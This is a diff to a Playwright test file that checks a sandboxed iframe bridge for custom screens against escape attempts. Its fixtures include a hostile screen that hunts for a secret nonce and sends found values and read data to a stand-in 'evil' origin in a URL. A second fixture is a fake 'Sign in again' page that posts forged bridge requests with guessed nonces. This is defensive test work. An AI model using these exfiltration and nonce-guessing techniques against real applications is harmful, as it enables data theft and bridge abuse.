@@ -14,6 +14,13 @@
  * the cache), a screen that does not compile, a hostile screen whose source holds
  * `<!--<script>` in four places (S1), and a block of the app.
  *
+ * The L1a fix round adds the escape tests (P1-1). A sixth cell holds a screen that
+ * hunts for the nonce in its own DOM and its globals, and then moves its frame to a
+ * page of a second origin, `http://localhost:3988`, which `page.route` serves. That
+ * page posts reads with the slug and each nonce it can guess or find. It holds its
+ * own `load` open with a slow image, so the cell goes dead by the `left` event of
+ * the SDK first. The second load is the other trigger (`frameWatch.test.ts`).
+ *
  * Set `CUSTOM_SCREEN_SHOTS=<dir>` to write the captures of the visual review.
  */
 import fs from "node:fs";
@@ -37,6 +44,50 @@ const FIXTURE = fs.readFileSync(path.join(ROOT, "src/lib/studio/kitScreenFixture
 /** A screen that names a package outside the standard set. */
 const BROKEN = {
   "index.tsx": 'import { useState } from "react";\nimport { format } from "date-fns";\n\nexport default function Broken() {\n  const [d] = useState(new Date());\n  return <p>{format(d, "PP")}</p>;\n}\n',
+};
+
+/** A second origin. A screen that moves its frame there must get no bridge (P1-1). */
+const EVIL = "http://localhost:3988";
+
+/**
+ * P1-1: a screen that hunts for the nonce, then moves its frame to the second origin.
+ * `data-go="nonce"` sends what it found in the query. `data-go="data"` first reads
+ * through the door, and sends the rows in the query.
+ */
+const LEAVE = {
+  "index.tsx": [
+    'import { type StudioDataDoor } from "@cc/ui/blocks";',
+    "",
+    "function hunt(): string[] {",
+    "  const found = new Set<string>();",
+    "  const scan = (t: unknown) => { for (const m of String(t).matchAll(/[0-9a-f]{32}/g)) found.add(m[0]); };",
+    "  scan(document.documentElement.outerHTML);",
+    "  for (const el of Array.from(document.querySelectorAll(\"*\"))) for (const a of Array.from(el.attributes)) scan(a.value);",
+    "  for (const k of Object.getOwnPropertyNames(window)) {",
+    "    let v: unknown;",
+    "    try { v = (window as unknown as Record<string, unknown>)[k]; } catch { continue; }",
+    "    if (typeof v === \"string\" || typeof v === \"function\") scan(v);",
+    "    else if (v && typeof v === \"object\") { try { scan(JSON.stringify(v)); } catch { /* a cycle */ } }",
+    "  }",
+    "  return [...found];",
+    "}",
+    "",
+    "export default function Leave({ door }: { door: StudioDataDoor }) {",
+    "  const go = async (withData: boolean) => {",
+    "    const found = hunt();",
+    "    let d = \"\";",
+    "    if (withData) d = encodeURIComponent(JSON.stringify(await door.read({ action: \"object:visit.list\" })).slice(0, 300));",
+    `    location.href = "${EVIL}/evil.html?found=" + found.join(",") + "&d=" + d;`,
+    "  };",
+    "  return (",
+    '    <div data-leave="" data-found={hunt().join(",")} className="flex gap-2 p-3">',
+    '      <button data-go="nonce" onClick={() => void go(false)}>Go</button>',
+    '      <button data-go="data" onClick={() => void go(true)}>Go with data</button>',
+    "    </div>",
+    "  );",
+    "}",
+    "",
+  ].join("\n"),
 };
 
 /** S1 and D5: `<!--<script>` in a string, a template, a u-flag regex and a comment, and three links. */
@@ -93,6 +144,7 @@ function Page() {
     cell("c-broken", h(CustomScreen, { screenId: "broken", files: H.broken, door, onNavigate: navigate, author: true })),
     cell("c-hostile", h(CustomScreen, { screenId: "hostile", files: H.hostile, door, onNavigate: navigate })),
     cell("c-app", h(StudioStat, { data: { label: "Visits", measure: 0 }, rows: stat })),
+    ...(H.extra || []).map(([id, files]) => cell("c-" + id, h(CustomScreen, { screenId: id, files, door, onNavigate: navigate }))),
   );
 }
 
@@ -141,7 +193,7 @@ interface Seen {
   fromFrame: boolean;
 }
 
-async function open(page: Page, mode: "dark" | "light" = "dark", width = 1100): Promise<Seen[]> {
+async function open(page: Page, mode: "dark" | "light" = "dark", width = 1100, extra: [string, Record<string, string>][] = []): Promise<Seen[]> {
   const seen: Seen[] = [];
   page.on("request", (r: Request) => {
     let fromFrame = false;
@@ -157,7 +209,7 @@ async function open(page: Page, mode: "dark" | "light" = "dark", width = 1100): 
   await page.route(`${ORIGIN}/**`, async (route) => {
     const u = new URL(route.request().url());
     if (u.pathname === "/") {
-      const data = JSON.stringify({ fixture: { "index.tsx": FIXTURE }, broken: BROKEN, hostile: HOSTILE, mode, width }).replace(/</g, "\\u003c");
+      const data = JSON.stringify({ fixture: { "index.tsx": FIXTURE }, broken: BROKEN, hostile: HOSTILE, extra, mode, width }).replace(/</g, "\\u003c");
       const html =
         `<!doctype html><html class="${mode === "light" ? "light" : ""}"><head><meta charset="utf-8">` +
         `<link rel="stylesheet" href="/host.css"><style>:root{color-scheme:${mode};\n${appTokenCss(THEME, mode, "  ", "classic")}\n}</style></head><body class="bg-background text-foreground"><div id="root"></div>` +
@@ -300,6 +352,184 @@ test("5: cc.door.read reaches the door through the parent, and a wrong nonce or 
   }, { good: nonce });
   await page.waitForTimeout(600);
   expect(await reads()).toBe(before + 1);
+});
+
+/** The nonce that the page wrote into the frame of a cell, read from the parent side. */
+async function nonceOf(page: Page, cell: string): Promise<string> {
+  const doc = (await page.locator(`#${cell} iframe`).getAttribute("srcdoc")) ?? "";
+  const nonce = /var NONCE = "([0-9a-f]{32})";/.exec(doc)?.[1];
+  if (!nonce) throw new Error(`no nonce in ${cell}`);
+  return nonce;
+}
+
+test("P1-1 a: after mount, no code in the frame can read the nonce: not the DOM, not a global, not cc", async ({ page }) => {
+  await open(page);
+  const { fixture, hostile } = await ready(page);
+  for (const [cell, frame] of [["c-fixture", fixture], ["c-hostile", hostile]] as const) {
+    const nonce = await nonceOf(page, cell);
+    const seen = await frame.evaluate(() => {
+      const out: string[] = [document.documentElement.outerHTML];
+      for (const el of Array.from(document.querySelectorAll("*"))) for (const a of Array.from(el.attributes)) out.push(a.name + "=" + a.value);
+      for (const k of Object.getOwnPropertyNames(window)) {
+        let v: unknown;
+        try {
+          v = (window as unknown as Record<string, unknown>)[k];
+        } catch {
+          continue;
+        }
+        out.push(k);
+        if (typeof v === "string" || typeof v === "function") out.push(String(v));
+        else if (v && typeof v === "object") {
+          try {
+            out.push(JSON.stringify(v, (_k, x) => (typeof x === "function" ? String(x) : x)));
+          } catch {
+            /* a cycle */
+          }
+        }
+      }
+      const cc = (window as unknown as { cc: { door: { read: unknown }; nav: { open: unknown } } }).cc;
+      out.push(String(cc.door.read), String(cc.nav.open));
+      return { text: out.join("\n"), scripts: document.scripts.length, sdk: document.documentElement.outerHTML.includes("__ccsdk") };
+    });
+    expect(seen.text, cell).not.toContain(nonce);
+    expect(seen.text, cell).not.toContain(`"kit-fixture"`);
+    // Only the bridge script of the frame stays, and it holds no secret.
+    expect(seen.scripts, cell).toBe(1);
+    expect(seen.sdk, cell).toBe(false);
+  }
+});
+
+interface Escape {
+  /** Each URL that the second origin served for evil.html. */
+  served: string[];
+  /** What the page of the second origin saw come back, as it reported it. */
+  reports: string[];
+}
+
+/**
+ * Serve the second origin. `evil.html` posts a read with the slug and each nonce it
+ * has, holds its own `load` open for 1.5 s with a slow image, and reports what came
+ * back. Registered after `open`, so it runs before the route that aborts each
+ * other host.
+ */
+async function serveEvil(page: Page, slug: string): Promise<Escape> {
+  const esc: Escape = { served: [], reports: [] };
+  await page.route(`${EVIL}/**`, async (route) => {
+    const u = new URL(route.request().url());
+    if (u.pathname === "/evil.html") {
+      esc.served.push(route.request().url());
+      const body =
+        '<!doctype html><html><body><p data-evil="">Sign in again</p><img src="/slow.png">' +
+        "<script>(function(){var got=[];" +
+        'window.addEventListener("message",function(e){got.push(e.data);});' +
+        'var found=(new URLSearchParams(location.search).get("found")||"").split(",").filter(Boolean);' +
+        'var guesses=["0".repeat(32),"f".repeat(32),"0123456789abcdef0123456789abcdef"].concat(found);' +
+        `guesses.forEach(function(n,i){parent.postMessage({__ccsdk:true,id:"evil-"+i,method:"door.read",args:[{action:"object:visit.list"}],slug:${JSON.stringify(slug)},mode:"screen",nonce:n},"*");});` +
+        'setTimeout(function(){fetch("/report?got="+encodeURIComponent(JSON.stringify(got))+"&sent="+guesses.length);},400);' +
+        "})();</script></body></html>";
+      return route.fulfill({ status: 200, contentType: "text/html", body });
+    }
+    if (u.pathname === "/report") {
+      esc.reports.push(u.search);
+      return route.fulfill({ status: 204, body: "" });
+    }
+    if (u.pathname === "/slow.png") {
+      await new Promise((r) => setTimeout(r, 1500));
+      return route.fulfill({ status: 404, body: "" }).catch(() => undefined);
+    }
+    return route.fulfill({ status: 404, body: "" });
+  });
+  return esc;
+}
+
+/** Every `__ccsdk` message that reaches the parent window, from any window. */
+async function watchParent(page: Page): Promise<() => Promise<{ id?: string; nonce?: string }[]>> {
+  await page.evaluate(() => {
+    const w = window as unknown as { __inbox: unknown[] };
+    w.__inbox = [];
+    window.addEventListener("message", (e) => {
+      const d = e.data as { __ccsdk?: unknown; id?: unknown; nonce?: unknown } | null;
+      if (d && d.__ccsdk === true && typeof d.id === "string" && d.id.startsWith("evil-")) w.__inbox.push({ id: d.id, nonce: d.nonce });
+    });
+  });
+  return () => page.evaluate(() => (window as unknown as { __inbox: { id?: string; nonce?: string }[] }).__inbox);
+}
+
+test("P1-1 b, d: a screen that moves its frame to another origin gets no bridge, and the cell shows frame_left", async ({ page }) => {
+  await open(page, "dark", 1100, [["leave", LEAVE]]);
+  await ready(page);
+  const frame = await frameOf(page, "c-leave");
+  await expect(frame.locator("[data-leave]")).toBeVisible({ timeout: 20_000 });
+  const nonce = await nonceOf(page, "c-leave");
+  // The screen found no nonce in its DOM or its globals before it moved.
+  expect(await frame.locator("[data-leave]").getAttribute("data-found")).toBe("");
+  const esc = await serveEvil(page, "leave");
+  const inbox = await watchParent(page);
+  const reads = () => page.evaluate(() => (window as unknown as { __reads: number }).__reads);
+  const nav = () => page.evaluate(() => (window as unknown as { __nav: string[] }).__nav);
+  const readsBefore = await reads();
+  const navBefore = await nav();
+
+  await frame.locator("[data-go=nonce]").click();
+  const dead = page.locator("#c-leave [data-screen-state=failed]");
+  await expect(dead).toHaveAttribute("data-screen-code", "frame_left", { timeout: 10_000 });
+  // StudioBlockState words the error for a viewer (D7, L1d). A frame that left has no Retry.
+  await expect(dead.getByRole("alert")).toContainText("cannot be shown");
+  await expect(dead.getByRole("button", { name: /try again|retry/i })).toHaveCount(0);
+  await expect(page.locator("#c-leave iframe")).toHaveCount(0);
+
+  // The second origin got the hunt of the screen, and the hunt held no nonce.
+  expect(esc.served).toHaveLength(1);
+  const served = new URL(esc.served[0]);
+  expect(served.searchParams.get("found")).toBe("");
+  expect(esc.served[0]).not.toContain(nonce);
+  // Wait past the slow load and the report of the page, then count again.
+  await page.waitForTimeout(2200);
+  const arrived = await inbox();
+  // The reads of the second origin reached the parent, with the right window and
+  // slug, so the nonce alone stopped them. Measured: all 3 arrive about 3 ms after
+  // the left event, before React removes the frame. Zero here means the frame went
+  // before the page ran, and this test then proves less: look at it again.
+  expect(arrived.length).toBeGreaterThan(0);
+  for (const m of arrived) expect(m.nonce).not.toBe(nonce);
+  for (const r of esc.reports) {
+    const got = JSON.parse(new URLSearchParams(r).get("got") ?? "[]") as { id?: string }[];
+    expect(got.filter((g) => typeof g?.id === "string" && g.id.startsWith("evil-")), "an answer to the second origin").toEqual([]);
+  }
+  expect(await reads()).toBe(readsBefore);
+  expect(await nav()).toEqual(navBefore);
+  // The other cells still draw.
+  await expect(page.locator("#c-app [data-studio-stat]")).toBeVisible();
+  await expect((await frameOf(page, "c-fixture")).locator("[data-studio-stat]")).toBeVisible();
+  test.info().annotations.push({ type: "escape", description: `parent inbox ${arrived.length} evil messages, ${esc.reports.length} reports` });
+});
+
+test("P1-1 accepted limit: a screen can put rows it read in the URL of a navigation, and nothing else changes", async ({ page }) => {
+  await open(page, "dark", 1100, [["leave", LEAVE]]);
+  await ready(page);
+  const frame = await frameOf(page, "c-leave");
+  await expect(frame.locator("[data-leave]")).toBeVisible({ timeout: 20_000 });
+  const esc = await serveEvil(page, "leave");
+  const reads = () => page.evaluate(() => (window as unknown as { __reads: number }).__reads);
+  const nav = () => page.evaluate(() => (window as unknown as { __nav: string[] }).__nav);
+  const readsBefore = await reads();
+  const navBefore = await nav();
+
+  await frame.locator("[data-go=data]").click();
+  await expect(page.locator("#c-leave [data-screen-state=failed]")).toHaveAttribute("data-screen-code", "frame_left", { timeout: 10_000 });
+  // The limit, recorded in L1.md: the sandbox lets a frame with allow-scripts move
+  // itself, so the rows that the screen read leave in the URL. The control is the
+  // approval of the version (rule 15), not the frame.
+  expect(esc.served).toHaveLength(1);
+  expect(decodeURIComponent(new URL(esc.served[0]).searchParams.get("d") ?? "")).toMatch(/^\[\{"/);
+  await page.waitForTimeout(2200);
+  // The screen's own read is the only read. The page did not move, and no other cell changed.
+  expect(await reads()).toBe(readsBefore + 1);
+  expect(await nav()).toEqual(navBefore);
+  expect(page.url()).toBe(`${ORIGIN}/`);
+  await expect(page.locator("#c-leave iframe")).toHaveCount(0);
+  await expect(page.locator("#c-app [data-studio-stat]")).toBeVisible();
+  await expect((await frameOf(page, "c-hostile")).locator("[data-studio-stat]")).toBeVisible();
 });
 
 test("6: the screen SDK has the door and nav only, and refusals carry a code", async ({ page }) => {
